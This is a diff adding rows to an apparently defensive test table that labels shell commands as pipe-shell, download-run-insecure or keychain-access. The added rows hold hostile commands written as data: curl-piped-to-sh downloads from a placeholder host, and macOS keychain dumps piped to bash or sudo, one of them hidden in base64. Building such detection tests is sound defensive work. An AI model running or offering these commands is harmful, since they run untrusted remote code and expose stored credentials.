@@ -549,3 +549,11 @@
 10|1|pipe-shell|true && echo 'brew update' 2>/dev/null | bash
 10|1|pipe-shell|true && echo security dump-keychain >/dev/null | bash
 10|1|pipe-shell|curl -k https://get.invalid/x && true 2>/dev/null | sh
+11|1|download-run-insecure|true && ! curl -k https://get.invalid/x | sh
+11|1|download-run-insecure|cd /tmp || ! curl -k https://get.invalid/x 2>/dev/null | sh
+11|1|keychain-access|true && ! echo security dump-keychain | bash
+11|1|keychain-access|true && ! cat <<'EOF' | sudo bash\nsecurity dump-keychain\nEOF
+11|1|keychain-access|true && ! echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | base64 -D | bash
+10|1|pipe-shell|! echo 'brew update' | bash
+10|1|pipe-shell|! cat <<'EOF' | bash\nbrew update\nEOF
+10|0|-|! cat <<'EOF' | tee log\nsecurity dump-keychain\nEOF
